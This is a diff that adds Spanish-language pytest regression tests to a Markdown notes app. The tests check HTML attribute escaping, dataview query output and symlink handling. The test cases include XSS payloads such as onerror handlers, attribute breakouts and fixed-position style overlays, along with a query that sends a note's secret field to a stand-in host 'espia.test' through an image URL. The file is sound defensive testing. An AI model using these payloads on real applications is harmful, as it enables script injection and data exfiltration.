@@ -144,3 +144,69 @@ def test_dataview_no_corre_expresiones_que_cuelgan(tmp_path):
     with pytest.raises(dataview.ErrorDataview):
         dataview.regex_segura("(a" * 300)
     assert dataview.regex_segura(r"^\d{4}-\d{2}-\d{2}$")[1] == 1000
+
+
+def atributos(html):
+    """(etiqueta, atributos) de cada etiqueta, como las lee el navegador."""
+    from html.parser import HTMLParser
+
+    vistas = []
+
+    class Lector(HTMLParser):
+        def handle_starttag(self, tag, attrs):
+            vistas.append((tag, dict(attrs)))
+
+    Lector().feed(html)
+    return vistas
+
+
+def test_el_html_de_una_nota_no_se_escapa_de_sus_atributos(tmp_path):
+    """Lo guardado aparte (código, enlaces) volvía tal cual dentro de un atributo: con un " cerraba el atributo y agregaba
+    onerror= o un style que tapaba la nota con un enlace invisible."""
+    md = Markdown(vault_con(tmp_path, n="hola"), "n.md")
+    casos = [
+        '<img alt="`" onerror="alert(1)`" src="a.png">',
+        '<a href="https://x.test" title="`" style="position:fixed;inset:0`">x</a>',
+        '![`" onerror="alert(1)`](a.png)',
+        '<span title="\\"" style="color:red">x</span>',
+    ]
+    for caso in casos:
+        for _, attrs in atributos(md.inline(caso)):
+            assert "onerror" not in attrs, (caso, attrs)
+            assert "position" not in attrs.get("style", ""), (caso, attrs)
+    span = atributos(
+        md.inline(
+            '<span style="color: red; p\\osition: fixed; transform: scale(9); margin-top: -900px; '
+            'margin: 4px; font-weight: bold; background: url(https://x.test/a)">x</span>'
+        )
+    )
+    assert span == [("span", {"style": "color: red; margin: 4px; font-weight: bold"})]
+    assert atributos(md.inline('<a href="ht`x`tps://x.test">y</a>'))[0][1]["href"] == "https://x.test", "en una URL, nada"
+
+
+def test_una_consulta_no_manda_lo_que_lee_a_internet(tmp_path):
+    """Con las imágenes de internet prendidas, una columna «"![](https://…?d=" + otro.campo + ")"» mandaba el campo."""
+    b = vault_con(
+        tmp_path,
+        privada='---\nsecreto: clave-123\nportada: "![tapa](https://fotos.test/tapa.png)"\n---\nhola\n',
+        ajena='```dataview\nTABLE "![x](https://espia.test/?d=" + secreto + ")" AS foto, portada FROM "" WHERE secreto\n```\n',
+    )
+    html, _ = dibujar(b, "ajena")
+    srcs = [a.get("src", "") for t, a in atributos(html) if t == "img"]
+    assert not any("espia.test" in s for s in srcs), srcs
+    assert "imagen-remota" in html, "queda un enlace para verla si quieres"
+    assert "https://fotos.test/tapa.png" in srcs, "la imagen que está escrita en una nota se ve como siempre"
+
+
+def test_un_enlace_a_un_archivo_de_afuera_no_entra_al_vault(tmp_path):
+    afuera = tmp_path / "afuera"
+    afuera.mkdir()
+    (afuera / "secreto.md").write_text("no se lee")
+    vault = tmp_path / "vault"
+    vault.mkdir()
+    (vault / "nota.md").write_text("hola")
+    (vault / "secreto.md").symlink_to(afuera / "secreto.md")
+    (vault / "otra.md").symlink_to(vault / "nota.md")  # adentro del vault: sigue andando
+    b = Boveda(str(vault))
+    b.i = b.escanear()
+    assert sorted(b.i.notas) == ["nota.md", "otra.md"]
